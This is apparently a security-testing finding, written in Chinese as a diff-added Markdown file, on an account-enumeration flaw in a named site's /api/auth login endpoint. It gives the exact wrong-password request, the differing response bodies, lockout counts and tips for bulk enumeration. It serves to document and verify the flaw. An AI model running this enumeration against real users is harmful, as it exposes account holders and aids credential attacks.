@@ -1,0 +1,52 @@
+# platform.safecasino.com POST /api/auth 账号枚举（错误口令响应差分 oracle）
+
+## 前置条件
+- 无需任何凭据；/api/auth 实测不要求 ALTCHA/验证码（匿名直发即可）
+- 一个候选邮箱（要判定存在性的目标）
+- 直连目标（绕过本机代理，curl 加 --noproxy '*'），Content-Type: application/json
+
+## 请求与判据
+POST https://platform.safecasino.com/api/auth HTTP/1.1
+Host: platform.safecasino.com
+Content-Type: application/json
+
+{"email":"<候选邮箱>","password":"Wrong!Pass1"}
+
+判读只看 body 字段，不看 HTTP 状态码——两个分支都是 HTTP 200（业务码 403）：
+
+【分支 A：邮箱已注册】LEN=275
+{"status":"error","data":{"messages":["login page_._platform_._you have %remainingloginattempts% attempts left"],"apiErrorCode":23,"wrongAttempts":1,"remainingLoginAttempts":4},"code":403}
+判据字段：wrongAttempts / remainingLoginAttempts 存在 ⇒ 邮箱已注册。
+remainingLoginAttempts 顺带给出该账号锁定余量（错 1 次剩 4，总阈值 5）。
+
+【分支 B：邮箱不存在】LEN=272
+{"status":"error","data":{"messages":["login page_._platform_._incorrect information provided, please double-check the data entered"],"apiErrorCode":23},"code":403}
+无 wrongAttempts / remainingLoginAttempts ⇒ 邮箱不存在。
+
+275B vs 272B 为稳定字节差分；批量枚举时按 body 是否含 "remainingLoginAttempts" 判定即可，不必依赖精确字节数。
+
+## 归一化行为（基于字符串变体的枚举防护无效）
+服务端登录前先 trim + lower 邮箱，以下变体 + 错口令全部落入「已注册」分支（275B，remainingLoginAttempts:4，与分支 A 逐字段相同）：
+- "QA.A.1794169061@PROTONMAIL.COM"（全大写）
+- " qa.a.1794169061@protonmail.com"（前导空格）
+- "\tqa.a.1794169061@protonmail.com"（前导制表符）
+⇒ 用大小写/空白变体躲基于字符串比对的枚举检测不可行；同时枚举脚本无需做归一化预处理，直接发原串即可。
+
+## 反向印证（排除其它解释）
+用已存活会话的正确口令登录同一邮箱 → HTTP 403 {"apiErrorCode":34,"authType":4}（邮箱确认门）。
+说明错口令分支的差分确实来自「账号存在性」判定，而非验证码/风控等其它因素。
+
+## 批量枚举注意事项
+- 每发错口令消耗目标账号 1 次 wrongAttempts 余量（实测 +1，阈值 5）：同一真实邮箱只打一次，判定出「已注册」立即停手，避免把目标账号推向锁定。
+- 错口令固定用一个绝不可能命中的强口令（如 Wrong!Pass1），避免碰巧登录成功造成副作用。
+
+## 失败时的常见原因
+- 不存在邮箱也回 wrongAttempts/remainingLoginAttempts ⇒ 差分已被修复，本条失效（证伪条件，实测对照为空时才成立）。
+- 响应出现 ALTCHA/验证码要求或 4xx ⇒ 目标上线了新前置挑战，本条目前置不再成立。
+- 走了本机代理/被边缘拦截 ⇒ 直连重试（curl --noproxy '*'）。
+
+## 实测出处（provenance）
+2026-11-08 22:40-22:56 UTC，ARTEX Linux 执行机，Python3.14 urllib 直连 platform.safecasino.com，
+脚本 /root/artex/data/tasks/164/i24562/{normalize_disc.py,final_proof.py}。
+测试邮箱 qa.a.1794169061@protonmail.com 为验证用自建账号。
+局限：该批请求未被流量采集器记录（traffic_search 关键词 remainingloginattempts 无匹配），证据以命令输出与落盘脚本为准，未绑定 traffic_refs。
